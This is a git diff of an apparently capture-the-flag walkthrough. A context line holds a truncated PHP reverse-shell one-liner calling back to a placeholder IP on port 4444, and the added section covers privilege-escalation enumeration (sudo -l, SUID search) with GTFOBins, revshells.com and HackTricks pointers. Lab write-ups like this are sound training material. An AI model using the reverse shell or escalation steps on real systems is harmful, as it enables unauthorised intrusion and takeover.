@@ -65,4 +65,28 @@ Executing the command `php -r '$sock=fsockopen("YOUR.IP.ADDRESS.LOCAL",4444);$pr
 
 Now you should be able to see the files on the terminal. But it seems you're not able to go deeper in to the system structure. We need to be able to escalate our privileges to become the root.
 
-Through [https://gtfobins.github.io/gtfobins/ssh/](https://gtfobins.github.io/gtfobins/ssh/) we'll be able to find exploits we can run here in this environment.
+7. Privilege Escalation
+7.1. Enumeration
+Once you have shell access, you can:
+
+Check sudo permissions:
+bash
+Copy
+Edit
+sudo -l
+Explore binaries with SUID bits:
+bash
+Copy
+Edit
+find / -perm -4000 2>/dev/null
+Reference [GTFOBins](https://gtfobins.github.io/) for potential privilege escalation paths.
+7.2. SSH Exploit (Example)
+If you find something interesting with SSH or other binaries, you can search GTFOBins for steps. For instance, if you have certain permissions to run ssh, you might be able to escalate privileges with a known exploit.
+
+(Adapt this section once you identify the actual escalation vector in the challenge.)
+
+
+Additional Resources
+[revshells.com](https://www.revshells.com/) for easily generating reverse shell payloads.
+[GTFOBins](https://gtfobins.github.io/) for privilege escalation techniques on various binaries.
+HackTricks for comprehensive enumeration and exploitation tips.
